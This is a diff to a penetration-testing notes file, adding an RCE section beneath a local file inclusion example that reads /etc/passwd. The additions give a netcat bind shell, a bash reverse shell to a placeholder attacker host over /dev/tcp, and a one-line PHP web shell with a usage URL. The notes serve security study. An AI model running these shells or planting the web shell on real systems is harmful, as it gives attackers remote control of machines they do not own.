@@ -38,3 +38,41 @@ http://example.com/index.php?file=../../../../etc/passwd
 RFI focuses on the execution of any arbitrary file from a remote location.
 
 # RCE
+
+## Bind Shell
+We open listener on vulnerable machine
+
+Below command on vulnerable machine:
+
+`nc -lvp 4444 -e /bin/bash`
+
+Below command on attacker machine: 
+
+`nc target_ip 4444`
+
+## Reverse Shell
+We open listener on attacker machine and connect to that from vulnerable machine
+
+Below command on attacker machine:
+
+`nc -lvp 4444`
+
+Below command on vulnerable machine:
+
+`bash -i >& /dev/tcp/attacker_ip/4444 0>&1`
+
+
+https://www.darkrelay.com/post/bind-and-reverse-shells
+
+
+## Web Shell
+Save the below content in a .php file and upload it to vulnerable machine:
+
+
+`<?php`
+`system($_GET['cmd']);`
+`?>`
+
+Then try to run commands like this 
+
+`http://target.com/shell.php?cmd=ls`
